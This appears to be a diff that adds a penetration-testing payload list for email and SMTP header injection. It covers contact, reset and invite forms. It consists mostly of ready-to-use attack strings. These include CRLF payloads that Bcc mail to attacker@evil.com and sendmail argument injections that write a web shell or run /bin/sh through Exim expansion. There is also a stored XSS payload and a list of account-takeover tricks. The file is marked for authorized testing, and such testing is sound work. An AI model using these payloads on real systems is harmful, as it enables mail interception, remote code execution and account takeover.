@@ -1,0 +1,43 @@
+# Email / SMTP Header Injection & Related (contact forms, reset, invite)
+# Inject newlines into an email field to add headers (Bcc), or abuse name/subject
+# fields. Also covers argument injection into sendmail. Authorized targets only.
+
+# ── SMTP header injection (CRLF into to/from/subject) ─────────────────────────
+victim@target.com%0d%0aBcc:attacker@evil.com
+victim@target.com%0aBcc:attacker@evil.com
+victim@target.com%0d%0aCc:attacker@evil.com
+"name%0d%0aBcc:attacker@evil.com"
+subject%0d%0aBcc:attacker@evil.com%0d%0a
+# inject a whole extra message / body:
+victim@target.com%0d%0aContent-Type:text/html%0d%0a%0d%0a<h1>spoofed</h1>
+# (see crlf.txt for encoding variants: %0a, Unicode ꘊ꘍, etc.)
+
+# ── Header fields to target ────────────────────────────────────────────────────
+# From, To, Cc, Bcc, Subject, Reply-To, Content-Type, MIME-Version
+# Any form field that lands in the raw email headers (name, company, subject).
+
+# ── sendmail / mail() argument injection (PHP mail 5th arg etc.) ──────────────
+# If the app passes the address to sendmail with extra args:
+attacker@evil.com -OQueueDirectory=/tmp -X/var/www/html/shell.php   # write a file
+victim@target.com -be ${run{/bin/sh -c id}}                          # Exim expansion
+# php mail() additional_parameters RCE class — test only in scope.
+
+# ── Email-based account takeover logic (not header injection, but email-flow) ─
+# - Password reset uses Host/X-Forwarded-Host → attacker link (host_header.txt).
+# - Signup/verify accepts  victim+evil@target.com / victim@target.com (+ trick) →
+#   claim/verify a target-looking address.
+# - Unicode/alias collision: admın@ (dotless ı) vs admin@ after normalization.
+# - "Email change" that sends confirmation to the OLD and sets NEW immediately.
+# - Reset token sent to attacker-controllable secondary address.
+
+# ── Second-order / stored (email rendered to staff) ───────────────────────────
+# Put XSS/HTML in a name/subject field that staff view in a webmail/CRM:
+<img src=x onerror=alert(document.domain)>        # fires in the admin's inbox view
+
+# ── SPF/DKIM/DMARC (spoofing — usually low/N-A alone) ─────────────────────────
+# Missing DMARC → spoof from@target.com. Report only with real phishing impact or
+# a chain (reset-link trust). Check: dig TXT target.com; dig TXT _dmarc.target.com
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Header injection: receive the Bcc'd mail at your address, or show the injected
+# header in the sent message. Reset/ATO: demonstrate taking over a test account.
